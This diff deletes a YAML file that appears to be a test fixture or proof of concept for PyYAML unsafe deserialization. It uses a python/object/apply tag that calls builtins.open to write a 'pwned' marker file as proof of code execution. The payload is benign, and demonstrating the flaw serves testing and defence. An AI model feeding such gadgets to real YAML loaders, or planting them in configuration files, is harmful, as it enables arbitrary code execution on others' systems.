@@ -1,9 +1,0 @@
-# Malicious configuration file demonstrating arbitrary code execution
-# This YAML exploits PyYAML's unsafe deserialization to execute Python code
-
-# This creates a file as proof of code execution
-!!python/object/apply:builtins.open
-args: ['data/pwned.txt', 'w']
-kwds:
-  encoding: utf-8
-state: "SECURITY BREACH: Arbitrary code executed via YAML deserialization!"
